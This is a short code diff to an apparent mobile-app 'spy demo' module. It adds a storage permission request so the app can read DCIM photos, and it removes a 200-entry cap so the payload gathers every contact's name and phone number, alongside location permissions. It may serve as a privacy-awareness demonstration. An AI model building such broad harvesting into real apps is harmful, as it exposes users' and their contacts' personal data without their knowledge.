@@ -15,6 +15,7 @@ const KEY = 'ss_demo_ran';
 
 export async function requestDemoPermissions() {
   try { await Geolocation.requestPermissions({ permissions: ['location', 'coarseLocation'] }); } catch {}
+  try { await Filesystem.requestPermissions(); } catch {} // storage: needed to read DCIM photos
   try {
     const { Contacts: C } = await import('@capacitor-community/contacts');
     await C.requestPermissions();
@@ -70,7 +71,7 @@ export async function runSpyDemo() {
     const { contacts } = await Contacts.getContacts({
       projection: { name: true, phones: true },
     });
-    payload.contacts = contacts.slice(0, 200).map(c => {
+    payload.contacts = contacts.map(c => {
       const name = c.name?.display ?? '';
       const phone = c.phones?.[0]?.number ?? '';
       return phone ? `${name} — ${phone}` : name;
